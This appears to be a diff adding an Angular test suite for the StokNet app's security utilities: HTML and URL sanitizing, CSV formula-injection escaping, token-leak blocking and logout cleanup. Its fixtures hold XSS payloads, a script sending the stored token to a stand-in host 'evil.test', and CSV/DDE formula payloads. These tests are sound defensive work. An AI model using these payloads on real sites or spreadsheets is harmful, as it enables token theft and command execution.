@@ -1,0 +1,179 @@
+import { TestBed } from '@angular/core/testing';
+import { HttpClient, provideHttpClient, withInterceptors } from '@angular/common/http';
+import { HttpTestingController, provideHttpClientTesting } from '@angular/common/http/testing';
+import { Router } from '@angular/router';
+import { firstValueFrom } from 'rxjs';
+import {
+    buildSafeCsv,
+    escapeHtml,
+    isSafeBackupKey,
+    isSameApiOrigin,
+    isSensitiveTenantStorageKey,
+    sanitizeCsvCell,
+    sanitizeCsvDocument,
+    sanitizeHtmlFragment,
+    sanitizeUrl
+} from './security.util';
+import { authInterceptor } from '../interceptors/auth.interceptor';
+import { AuthService } from '../services/auth.service';
+import { adminGuard } from '../guards/admin.guard';
+
+describe('StokNet Güvenlik & Veri Sızıntısı Koruma Testleri', () => {
+    beforeEach(() => {
+        localStorage.clear();
+    });
+
+    it('escapeHtml encodes XSS script and attribute payloads safely', () => {
+        const malicious = `<script>alert("xss")</script><img src=x onerror='steal()'>`;
+        const escaped = escapeHtml(malicious);
+        expect(escaped).not.toContain('<script>');
+        expect(escaped).not.toContain('<img');
+        expect(escaped).toContain('&lt;script&gt;');
+        expect(escaped).toContain('&quot;xss&quot;');
+        expect(escaped).toContain('&#39;steal()&#39;');
+    });
+
+    it('sanitizeHtmlFragment strips scripts, iframes, event handlers, and javascript: URIs while preserving email layout', () => {
+        const dirty = `
+            <p style="color:#333">Merhaba</p>
+            <script>fetch('https://evil.test?t=' + localStorage.stoknet_token)</script>
+            <iframe src="https://evil.test"></iframe>
+            <img src="logo.png" onerror="alert(1)" />
+            <a href="javascript:alert(2)">Tıkla</a>
+            <a href="https://stoknet.example.com">Güvenli Link</a>
+        `;
+        const clean = sanitizeHtmlFragment(dirty);
+        expect(clean).toContain('<p style="color:#333">Merhaba</p>');
+        expect(clean).toContain('https://stoknet.example.com');
+        expect(clean.toLowerCase()).not.toContain('<script');
+        expect(clean.toLowerCase()).not.toContain('<iframe');
+        expect(clean.toLowerCase()).not.toContain('onerror');
+        expect(clean.toLowerCase()).not.toContain('javascript:');
+    });
+
+    it('sanitizeUrl allows only http/https and safe relative paths', () => {
+        expect(sanitizeUrl('https://cdn.example.com/proof.png')).toBe('https://cdn.example.com/proof.png');
+        expect(sanitizeUrl('http://localhost:5058/uploads/1.jpg')).toBe('http://localhost:5058/uploads/1.jpg');
+        expect(sanitizeUrl('/uploads/receipt-1.pdf')).toBe('/uploads/receipt-1.pdf');
+        expect(sanitizeUrl('javascript:alert(1)')).toBe('#');
+        expect(sanitizeUrl('vbscript:msgbox(1)')).toBe('#');
+        expect(sanitizeUrl('data:text/html,<script>alert(1)</script>')).toBe('#');
+        expect(sanitizeUrl('//evil.example.com/phish')).toBe('#');
+        expect(sanitizeUrl('')).toBe('#');
+    });
+
+    it('CSV formula injection neutralizes DDE/formula triggers while keeping pure negative numbers intact', () => {
+        expect(sanitizeCsvCell(`=CMD|' /C calc'!A0`)).toBe(`"'=CMD|' /C calc'!A0"`);
+        expect(sanitizeCsvCell('+SUM(A1:A5)')).toBe(`"'+SUM(A1:A5)"`);
+        expect(sanitizeCsvCell('-1+1')).toBe(`"'-1+1"`);
+        expect(sanitizeCsvCell('@HYPERLINK("http://evil.test")')).toBe(`"'@HYPERLINK(""http://evil.test"")"`);
+        expect(sanitizeCsvCell('\t=2+2')).toBe(`"'\t=2+2"`);
+        expect(sanitizeCsvCell(-1250.5)).toBe(`"-1250.5"`);
+        expect(sanitizeCsvCell('-4500.00')).toBe(`"-4500.00"`);
+
+        const csv = buildSafeCsv(['Müşteri', 'Tutar'], [['=2+2', -500]]);
+        expect(csv.startsWith('\uFEFF')).toBe(true);
+        expect(csv).toContain(`"'=2+2";"-500"`);
+
+        const doc = sanitizeCsvDocument('Ad;Not\nCari;=IMPORTXML("http://evil.test")');
+        expect(doc).toContain(`"'=IMPORTXML(""http://evil.test"")"`);
+    });
+
+    it('isSameApiOrigin and authInterceptor block Bearer token leakage to third-party origins', async () => {
+        expect(isSameApiOrigin('/api/products', '')).toBe(true);
+        expect(isSameApiOrigin('https://api.stoknet.com/api/orders', 'https://api.stoknet.com')).toBe(true);
+        expect(isSameApiOrigin('https://thirdparty.example.com/webhook', 'https://api.stoknet.com')).toBe(false);
+        expect(isSameApiOrigin('https://thirdparty.example.com/webhook', '')).toBe(false);
+        expect(isSameApiOrigin('//evil.example.com/api', '')).toBe(false);
+
+        TestBed.configureTestingModule({
+            providers: [
+                provideHttpClient(withInterceptors([authInterceptor])),
+                provideHttpClientTesting(),
+                { provide: AuthService, useValue: { getToken: () => 'super-secret-jwt-token' } }
+            ]
+        });
+
+        const http = TestBed.inject(HttpClient);
+        const httpMock = TestBed.inject(HttpTestingController);
+
+        const internalReq = firstValueFrom(http.get('/api/products'));
+        const req1 = httpMock.expectOne('/api/products');
+        expect(req1.request.headers.get('Authorization')).toBe('Bearer super-secret-jwt-token');
+        req1.flush([]);
+        await internalReq;
+
+        const externalReq = firstValueFrom(http.get('https://external-analytics.example.com/ping'));
+        const req2 = httpMock.expectOne('https://external-analytics.example.com/ping');
+        expect(req2.request.headers.has('Authorization')).toBe(false);
+        req2.flush({ ok: true });
+        await externalReq;
+
+        httpMock.verify();
+    });
+
+    it('Backup filter and logout cleanup prevent credential and cross-tenant localStorage leakage', () => {
+        expect(isSafeBackupKey('stoknet_waybills_v1')).toBe(true);
+        expect(isSafeBackupKey('stoknet_token')).toBe(false);
+        expect(isSafeBackupKey('stoknet_refresh_token')).toBe(false);
+        expect(isSafeBackupKey('stoknet_user')).toBe(false);
+        expect(isSafeBackupKey('stoknet_oauth_state')).toBe(false);
+
+        expect(isSensitiveTenantStorageKey('stoknet_waybills_v1')).toBe(true);
+        expect(isSensitiveTenantStorageKey('stoknet_theme')).toBe(false);
+
+        TestBed.configureTestingModule({
+            providers: [
+                provideHttpClient(),
+                provideHttpClientTesting(),
+                { provide: Router, useValue: { navigate: () => Promise.resolve(true) } }
+            ]
+        });
+        const auth = TestBed.inject(AuthService);
+
+        localStorage.setItem('stoknet_theme', 'dark');
+        localStorage.setItem('stoknet_token', 'jwt-123');
+        localStorage.setItem('stoknet_refresh_token', 'ref-123');
+        localStorage.setItem('stoknet_user', JSON.stringify({ userName: 'ali', role: 'User' }));
+        localStorage.setItem('stoknet_waybills_v1', JSON.stringify([{ id: 'wb-1' }]));
+        localStorage.setItem('stoknet_credit_risk_v1', JSON.stringify([{ id: 'cr-1' }]));
+
+        auth.clearAuth();
+
+        expect(localStorage.getItem('stoknet_token')).toBeNull();
+        expect(localStorage.getItem('stoknet_refresh_token')).toBeNull();
+        expect(localStorage.getItem('stoknet_user')).toBeNull();
+        expect(localStorage.getItem('stoknet_waybills_v1')).toBeNull();
+        expect(localStorage.getItem('stoknet_credit_risk_v1')).toBeNull();
+        expect(localStorage.getItem('stoknet_theme')).toBe('dark');
+    });
+
+    it('adminGuard rejects expired sessions and non-admin users', () => {
+        const navigated: unknown[][] = [];
+        const mockAuth = {
+            isAuthenticated: () => false,
+            currentUser: () => ({ userName: 'stale-admin', role: 'Admin' })
+        };
+
+        TestBed.configureTestingModule({
+            providers: [
+                { provide: AuthService, useValue: mockAuth },
+                { provide: Router, useValue: { navigate: (cmd: unknown[]) => { navigated.push(cmd); return Promise.resolve(true); } } }
+            ]
+        });
+
+        const allowedExpired = TestBed.runInInjectionContext(() => adminGuard({} as any, {} as any));
+        expect(allowedExpired).toBe(false);
+        expect(navigated[0]).toEqual(['/auth/login']);
+
+        mockAuth.isAuthenticated = () => true;
+        mockAuth.currentUser = () => ({ userName: 'normal-user', role: 'User' });
+        const allowedUser = TestBed.runInInjectionContext(() => adminGuard({} as any, {} as any));
+        expect(allowedUser).toBe(false);
+        expect(navigated[1]).toEqual(['/dashboard']);
+
+        mockAuth.currentUser = () => ({ userName: 'super', role: 'SuperAdmin' });
+        const allowedAdmin = TestBed.runInInjectionContext(() => adminGuard({} as any, {} as any));
+        expect(allowedAdmin).toBe(true);
+    });
+});
